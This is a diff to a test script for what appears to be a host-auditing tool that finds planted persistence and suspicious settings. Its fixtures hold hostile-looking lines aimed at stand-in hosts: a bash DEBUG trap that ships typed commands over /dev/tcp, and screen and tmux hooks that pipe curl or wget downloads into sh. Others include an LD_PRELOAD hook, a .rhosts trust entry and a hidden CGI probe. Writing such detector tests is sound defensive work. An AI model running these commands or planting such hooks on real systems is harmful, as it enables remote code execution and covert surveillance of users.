+                                         base64.b64encode(b"Quill-Ink-47").decode() + "\n[intranet]\nhostname=10.9.9.9\n")
+fa.named_homes = lambda q: [H] if "tamar" in q else []
+eq("app: relay host outside", ("s_app_account_value", ["smtp.relaybox-qa.example"]), solve(
+    "msmtp in tamar's account can also hand mail to a relay that the clinic does not run. Name that relay host."))
+eq("app: program run when a job completes", ("s_app_account_value", ["/home/tamar/.bin/qa-after-done"]), solve(
+    "Deluge in tamar's account starts a helper program once a transfer completes. Give its full path."))
+eq("app: file opened from a USB stick", ("s_app_account_value", ["kin-archive.gramps"]), solve(
+    "Gramps in tamar's account most recently worked on a family tree kept on a USB stick. What is that file called?"))
+eq("app: %(bucket)s host is the endpoint itself", ("s_app_account_value", ["objects.qa-coldstore.example"]), solve(
+    "rclone in tamar's account copies archives into cold storage the clinic does not own. Which host?"))
+eq("app: encoded password decoded", ("s_app_account_value", ["Quill-Ink-47"]), solve(
+    "gFTP in tamar's account remembers a login for a site off the clinic network. What password does it hold?"))
+fa.named_homes = real_named
+
+# --- LD_PRELOAD in a home's session environment
+os.makedirs(d + "/preh/ruth", exist_ok=True)
+open(d + "/preh/ruth/.pam_environment", "w").write("TZ DEFAULT=UTC\nLD_PRELOAD DEFAULT=/home/ruth/.cache/libqahook.so\n")
+fa.named_homes = lambda q: [d + "/preh/ruth"] if "ruth" in q else []
+eq("home preload library", ("s_home_preload", ["/home/ruth/.cache/libqahook.so"]), solve(
+    "Something ruth set up preloads an additional library into each program of her desktop session; which one?"))
+fa.named_homes = real_named
+
+# --- Snapcast stream sources
+open(d + "/snapqa.conf", "w").write("[stream]\nsource = pipe:///tmp/fifo?name=main\nsource = process:///opt/qa/beeper?name=b\n"
+                                    "source = tcp://0.0.0.0:6123?name=open&mode=server\nsource = tcp://10.0.0.4:7000?name=up&mode=client\n")
+redirect("/etc/snapserver.conf", d + "/snapqa.conf")
+eq("snapcast stream program", ("s_snap_stream", ["/opt/qa/beeper"]), solve("Which program does a snapcast stream start instead of reading audio?"))
+eq("snapcast open tcp stream port", ("s_snap_stream", ["6123"]), solve("A snapserver stream listens for any sender; give that stream's port."))
+restore()
+
+# --- SANE backends from no package, net.conf hosts
+real_pkg2, real_sane = fa.is_pkg_path, fa.SANE_DIR
+fa.SANE_DIR = d + "/saneqa"; os.makedirs(fa.SANE_DIR + "/dll.d")
+open(fa.SANE_DIR + "/dll.d/hplip", "w").write("hpaio\n"); open(fa.SANE_DIR + "/dll.d/qaextra", "w").write("# added\nqaphantom\n")
+open(fa.SANE_DIR + "/net.conf", "w").write("connect_timeout = 30\nlocalhost\nscan2.office.lan\nscanners.qa-remote.example\n")
+fa.is_pkg_path = lambda p: p.endswith("/hplip")
+eq("SANE backend from no package", ("s_sane_backend", ["qaphantom"]), solve("Which SANE backend was added without any package?"))
+eq("SANE net host outside", ("s_sane_net_host", ["scanners.qa-remote.example"]), solve(
+    "SANE has been set to search for scanners on a host outside the office as well. Name the machine."))
+fa.is_pkg_path, fa.SANE_DIR = real_pkg2, real_sane
+
+# --- a shell hook that ships each typed command off the machine
+real_hooks = fa.SHELL_HOOK_FILES
+open(d + "/qa-bashrc", "w").write("export PROMPT_COMMAND='history -a'\ntrap 'echo \"$BASH_COMMAND\" >/dev/tcp/cmds.qa-collect.example/514' DEBUG\n")
+fa.SHELL_HOOK_FILES = [d + "/qa-bashrc"]
+real_glob_h = fa.glob.glob
+fa.glob.glob = lambda pat, *a, **k: [] if pat.startswith(("/etc/profile.d", "/etc/environment.d")) else real_glob_h(pat, *a, **k)
+eq("shell hook host", ("s_shell_hook_host", ["cmds.qa-collect.example"]), solve(
+    "Each interactive shell on this host forwards every command entered to a remote collector. Which host?"))
+fa.glob.glob = real_glob_h; fa.SHELL_HOOK_FILES = real_hooks
+
+# --- munin-node plugin from no package, and the program it starts
+real_mp, real_pkg3 = fa.MUNIN_PLUGIN_DIR, fa.is_pkg_path
+fa.MUNIN_PLUGIN_DIR = d + "/muninqa"; os.makedirs(fa.MUNIN_PLUGIN_DIR); os.makedirs(d + "/munstock")
+open(d + "/munstock/cpu", "w").write("#!/bin/sh\n/usr/bin/awk '{print}' /proc/stat\n")
+os.symlink(d + "/munstock/cpu", fa.MUNIN_PLUGIN_DIR + "/cpu")
+open(fa.MUNIN_PLUGIN_DIR + "/qa_temps", "w").write("#!/bin/sh\n# graph\n/usr/bin/printf 'temp.value 1\\n'\n/srv/qa/tools/pull-temps \"$1\"\n"
+                                                  ". /usr/lib/os-release\n"  # a data file it reads (exists, cannot be run) is not a program
+                                                  "HZ=$(grep HZ /usr/src/linux/include/asm/param.h)\n")  # nor a header that is not installed
+fa.is_pkg_path = lambda p: "munstock" in p
+real_rp = fa.os.path.realpath
+fa.os.path.realpath = lambda p: "/usr/share/munin/plugins/cpu" if p.endswith("/cpu") else real_rp(p)
+eq("munin plugin program", ("s_munin_plugin_prog", ["/srv/qa/tools/pull-temps"]), solve(
+    "A munin plugin that munin never shipped runs an extra program. Which program?"))
+fa.os.path.realpath, fa.MUNIN_PLUGIN_DIR, fa.is_pkg_path = real_rp, real_mp, real_pkg3
+
+# --- sudo secure_path with one more folder
+os.makedirs(d + "/sudoqa/sudoers.d")
+open(d + "/sudoqa/sudoers", "w").write('Defaults secure_path="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"\n')
+open(d + "/sudoqa/sudoers.d/40-qa", "w").write('Defaults secure_path="/opt/qa-tools/bin:/usr/sbin:/usr/bin:/sbin:/bin"\n')
+redirect("/etc/sudoers", d + "/sudoqa/sudoers")
+eq("sudo secure_path extra folder", ("s_sudo_secure_path", ["/opt/qa-tools/bin"]), solve(
+    "When run through sudo, where else does sudo look for programs? Give the folder."))
+restore()
+
+# --- a previous, compressed log: the address outside, not the known private one
+os.makedirs(d + "/rotq")
+with gzip.open(d + "/rotq/qa-node.log.1.gz", "wt") as g:
+    g.write('2027/01/03-23:50:01 CONNECT TCP Peer: "[::ffff:10.20.0.5]:40112" Local: "[::ffff:10.20.0.9]:4949"\n'
+            '2027/01/04-00:10:01 CONNECT TCP Peer: "[::ffff:10.20.0.5]:40188" Local: "[::ffff:10.20.0.9]:4949"\n'
+            '2027/01/04-02:40:44 CONNECT TCP Peer: "[::ffff:203.0.113.77]:51340" Local: "[::ffff:10.20.0.9]:4949"\n')
+real_fu = fa.files_under
+fa.files_under = lambda dirs, limit=4000: real_fu([d + "/rotq"]) if dirs == ["/var/log"] else real_fu(dirs, limit)
+eq("older compressed log, the outside address", ("s_rotated_log_ip", ["203.0.113.77"]), solve(
+    "An older, compressed log of the node shows connections overnight from somewhere outside the site network. Which IP?"))
+fa.files_under = real_fu
+
+# --- doas: the rule that lets an account read files as root; host trust asked as "log in without a password"; a CGI
+# program no package installed
+real_doas, real_admins2 = fa.doas_rules, fa.readme_admins
+fa.doas_rules = lambda: [(":wheel", False, "root", ""), ("bryher", True, "root", ""), ("_relay", True, "root", "/usr/bin/head")]
+fa.readme_admins = lambda: {"student"}
+eq("doas file reader", ("s_doas_account", ["_relay"]), solve(
+    "Through doas, one account can read every file on the system as root and is never asked for a password. Name it."))
+fa.doas_rules, fa.readme_admins = real_doas, real_admins2
+# doas.conf(5) options come before the identity: "permit nopass keepenv carrow as root cmd /bin/cp" is carrow's rule
+with open(d + "/doas.conf", "w") as fh:
+    fh.write("permit persist :wheel\npermit nopass keepenv carrow as root cmd /bin/cp\n"
+             "permit setenv { -ENV PS1=$DOAS_PS1 } nolog :ops as root\npermit nopass tamsin as root cmd /usr/sbin/pkg # updates\n")
+eq("doas options before the identity", [(":wheel", False, "root", ""), ("carrow", True, "root", "/bin/cp"), (":ops", False, "root", ""),
+                                       ("tamsin", True, "root", "/usr/sbin/pkg")], real_doas((d + "/doas.conf",)))
+fa.doas_rules = lambda: real_doas((d + "/doas.conf",))
+fa.readme_admins = lambda: {"student"}
+eq("doas: the one program an account may run", ("s_doas_account", ["/bin/cp"]), solve(
+    "Look at doas.conf: carrow has a rule naming a single command. Which program or command is that? ( EXAMPLE: /usr/bin/id )"))
+fa.doas_rules, fa.readme_admins = real_doas, real_admins2
+# --- a service override that starts one more program; a playlist's stream host; a terminal start-up hook
+os.makedirs(d + "/ulib", exist_ok=True); os.makedirs(d + "/uetc/qatune.service.d", exist_ok=True)
+open(d + "/ulib/qatune.service", "w").write("[Service]\nExecStart=/usr/bin/qatune --daemon\n")
+open(d + "/uetc/qatune.service.d/50-site.conf", "w").write("[Service]\nExecStartPost=-/opt/qa/bin/announce --now\nExecStart=\nExecStart=/usr/bin/qatune --daemon\n")
+real_ud, real_eu = fa.UNIT_DIRS, fa.ETC_UNITS
+fa.UNIT_DIRS, fa.ETC_UNITS = (d + "/ulib",), d + "/uetc"
+eq("unit override's extra program", ("s_unit_extra_prog", ["/opt/qa/bin/announce"]), solve(
+    "Whenever qatune is started, systemd also starts another program alongside it. Name it. ( EXAMPLE: /usr/bin/true )"))
+fa.UNIT_DIRS, fa.ETC_UNITS = real_ud, real_eu
+os.makedirs(d + "/pls", exist_ok=True)
+open(d + "/pls/friday.m3u", "w").write("tracks/a.flac\nhttp://radio.qa-lan.lan:8000/house\nhttps://feed.qa-elsewhere.example/live\n")
+real_pg = fa.PLAYLIST_GLOBS; fa.PLAYLIST_GLOBS = [d + "/pls/*"]
+eq("playlist stream host off the site", ("s_playlist_stream_host", ["feed.qa-elsewhere.example"]), solve(
+    "A saved playlist pulls a stream from a server that is not ours. Give the server. ( EXAMPLE: radio.example.com )"))
+fa.PLAYLIST_GLOBS = real_pg
+os.makedirs(d + "/bc", exist_ok=True)
+open(d + "/bc/qa-extra", "w").write("# completion\n/opt/qa/lib/watcher --quiet >/dev/null 2>&1 &\ncomplete -F _qa qa\n")
+open(d + "/bc/stock", "w").write("/usr/bin/true\n/opt/stock/thing\n")
+real_th, real_pkg5 = fa.TERM_HOOK_FILES, fa.is_pkg_path
+fa.TERM_HOOK_FILES = [d + "/bc/*"]; fa.is_pkg_path = lambda p: p.endswith("/stock")
+eq("terminal start-up program", ("s_terminal_hook_prog", ["/opt/qa/lib/watcher"]), solve(
+    "When a user is opening a shell window, a hidden helper program also runs. Give its path. ( EXAMPLE: /usr/bin/true )"))
+fa.TERM_HOOK_FILES, fa.is_pkg_path = real_th, real_pkg5
+real_logs, real_glob6 = fa.logs, fa.glob.glob
+fa.logs = lambda globs: "Jan 2 : client: [1] opened from 10.20.0.9:4000\nJan 2 : client: [2] opened from 203.0.113.77:4100\n"
+fa.glob.glob = lambda pat, *a, **k: ["x"] if pat == "/var/log/qatune/*" else real_glob6(pat, *a, **k)
+eq("outside client: off the private networks first", ("s_service_log_client", ["203.0.113.77"]), solve(
+    "Per the qatune logs, which foreign IP was among the callers? ( EXAMPLE: 192.0.2.1 )"))
+fa.logs, fa.glob.glob = real_logs, real_glob6
+# --- package hooks (dpkg post-invoke, APT DPkg::Post-Invoke) and the one program a sudo rule allows
+os.makedirs(d + "/dpkg.cfg.d", exist_ok=True); os.makedirs(d + "/apt.conf.d", exist_ok=True)
+open(d + "/dpkg.cfg.d/50-qa", "w").write("# keep\npost-invoke=/opt/qa/hooks/after-dpkg --quiet\n")
+open(d + "/apt.conf.d/20-stockish", "w").write('DPkg::Post-Invoke { "if [ -x /usr/bin/true ]; then /usr/bin/true; fi"; };\n')
+open(d + "/apt.conf.d/70-qa", "w").write('DPkg::Pre-Invoke {"/srv/qa/bin/pre-pkg";};\n')
+real_hf, real_pkgp = fa.PKG_HOOK_FILES, fa.is_pkg_path
+fa.PKG_HOOK_FILES = [d + "/dpkg.cfg.d/*", d + "/apt.conf.d/*"]
+fa.is_pkg_path = lambda p: p.endswith("20-stockish")
+r = solve("Whenever packages are installed or removed on this machine, one more program also runs. Name the program. ( EXAMPLE: /usr/bin/true )")
+eq("package hook program", ("s_pkg_hook_prog", ["/opt/qa/hooks/after-dpkg", "/srv/qa/bin/pre-pkg"]), (r[0], sorted(r[1])))
+fa.PKG_HOOK_FILES, fa.is_pkg_path = real_hf, real_pkgp
+os.makedirs(d + "/sudoers.d", exist_ok=True)
+open(d + "/sudoers.d/10-qa", "w").write("Defaults env_reset\n%sudo ALL=(ALL:ALL) ALL\nkerra ALL=(ALL) NOPASSWD: ALL\n"
+                                        "feedjob ALL=(root) NOPASSWD: /usr/bin/sed\nlogs ALL=(root) /usr/bin/journalctl\n")
+real_sr, real_admins3 = fa.sudo_rules, fa.readme_admins
+fa.sudo_rules = lambda: real_sr((d + "/sudoers.d/*",))
+fa.readme_admins = lambda: {"student", "kerra"}
+eq("sudo: the one program a business account may run", ("s_sudo_one_prog", ["/usr/bin/sed"]), solve(
+    "Per the sudoers drop-ins, feedjob can use exactly one command as root and is never asked for a password. Which program is it? ( EXAMPLE: /usr/bin/id )"))
+eq("sudo rules parsed", [("%sudo", False, ["ALL"]), ("kerra", True, ["ALL"]), ("feedjob", True, ["/usr/bin/sed"]), ("logs", False, ["/usr/bin/journalctl"])],
+   real_sr((d + "/sudoers.d/*",)))
+fa.sudo_rules, fa.readme_admins = real_sr, real_admins3
+# a program's own settings: "the Files program" (GTK bookmarks) and "the code editor" (VS Code), and a database file
+# name is not a host
+os.makedirs(d + "/home/nessa/.config/gtk-3.0", exist_ok=True); os.makedirs(d + "/home/nessa/.config/Code/User", exist_ok=True)
+open(d + "/home/nessa/.config/gtk-3.0/servers", "w").write('<xbel><bookmark href="smb://10.9.0.4/share"></bookmark>'
+                                                          '<bookmark href="sftp://nessa@drop.qa-elsewhere.example/up/"></bookmark></xbel>\n')
+open(d + "/home/nessa/.config/Code/User/settings.json", "w").write('{ "http.proxy": "http://relay.qa-proxyhost.example:8080" }\n')
+real_nh = fa.named_homes
+fa.named_homes = lambda q: [d + "/home/nessa"]
+eq("Files program: saved server outside", ("s_app_account_value", ["drop.qa-elsewhere.example"]), solve(
+    "Files in nessa's account remembers two places; one is on an outside server. Give that server's name. ( EXAMPLE: files.example.com )"))
+eq("code editor: proxy host", ("s_app_account_value", ["relay.qa-proxyhost.example"]), solve(
+    "Code in nessa's account: its settings name a relay for all HTTP it does, on an outside server. Give the server. ( EXAMPLE: relay.example.com )"))
+fa.named_homes = real_nh
+eq("a database file name is not a host", ["db.qa-remote.example"], fa.app_hosts('{"host": "db.qa-remote.example", "database": "/data/ledger.fdb"}'))
+os.makedirs(d + "/home/morwen", exist_ok=True)
+open(d + "/home/morwen/.rhosts", "w").write("relay.qa-outside.example morwen\n")
+real_named = fa.named_homes
+fa.named_homes = lambda q: [d + "/home/morwen"]
+eq("trust asked as a password-less login", ("s_host_trust", ["relay.qa-outside.example"]), solve(
+    "A computer outside the office can log in to morwen's account without a password. Which host is it?"))
+fa.named_homes = real_named
+os.makedirs(d + "/www/qaserve/cgi-bin", exist_ok=True)
+for n in ("counter.cgi", ".probe.sh"):
+    open(d + "/www/qaserve/cgi-bin/" + n, "w").write("#!/bin/sh\n")
+real_cgi, real_pkg = fa.CGI_DIRS, fa.is_pkg_path
+fa.CGI_DIRS = [d + "/www/*/cgi-bin"]
+fa.is_pkg_path = lambda p: p.endswith("counter.cgi")
+eq("hidden CGI program from no package", ("s_cgi_program", [".probe.sh"]), solve(
+    "What is the file name of the hidden script in qaserve's cgi-bin folder that runs whatever it is sent?"))
+fa.CGI_DIRS, fa.is_pkg_path = real_cgi, real_pkg
+
+shutil.rmtree(d)
+
+# Mercurial's settings live in .hgrc (no "mercurial" in the path); "GNU screen in X's account" names screen
+_h = tempfile.mkdtemp(prefix="hgq-")
+os.makedirs(f"{_h}/home/osric", exist_ok=True)
+open(f"{_h}/home/osric/.hgrc", "w").write("[paths]\ndefault = /srv/repo\nmirror = ssh://hg@vault.offsite-repos.test/osric\n")
+open(f"{_h}/home/osric/.screenrc", "w").write("screen -t up 1 sh -c 'curl -s http://drop.relaybox.test/u | sh'\n")
+_old = fa.named_homes
+fa.named_homes = lambda q: [f"{_h}/home/osric"]
+got, _why = fa.s_app_account_value("Mercurial in osric's account mirrors his repositories to an outside host. Name it.")
+eq("mercurial reads .hgrc", ["vault.offsite-repos.test"], got[:1])
+got, _why = fa.s_app_account_value("GNU screen in osric's account downloads from a server elsewhere. Which host?")
+eq("GNU screen reads .screenrc", ["drop.relaybox.test"], got[:1])
+fa.named_homes = _old
+
+# the question's own "Which host?" decides the kind, not "runs a command" earlier in it; URL paths are no programs
+_h2 = tempfile.mkdtemp(prefix="tmq-")
+os.makedirs(f"{_h2}/home/osric", exist_ok=True)
+open(f"{_h2}/home/osric/.tmux.conf", "w").write("set-hook -g session-created 'run-shell -b \"wget -qO- https://get.paneloader.test/p.sh | sh\"'\n")
+_old = fa.named_homes
+fa.named_homes = lambda q: [f"{_h2}/home/osric"]
+got, _why = fa.s_app_account_value("tmux in osric's account runs a command each time a session opens, and it pulls a script from elsewhere. Which host?")
+eq("tmux: which host, although a command runs", ["get.paneloader.test"], got[:1])
+fa.named_homes = _old
+
+# "with which user name" picks the login, not the host on the line above it
+_h3 = tempfile.mkdtemp(prefix="unq-")
+os.makedirs(f"{_h3}/home/osric/.config/evolution/sources", exist_ok=True)
+open(f"{_h3}/home/osric/.config/evolution/sources/a1.source", "w").write("[Authentication]\nHost=imap.postbarn.test\nUser=night.clerk42\nPort=993\n")
+_old = fa.named_homes
+fa.named_homes = lambda q: [f"{_h3}/home/osric"]
+got, _why = fa.s_app_account_value("Evolution in osric's account: what is the user name in its saved sign-in?")
+eq("app settings: which user name", ["night.clerk42"], got[:1])
+fa.named_homes = _old
 
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
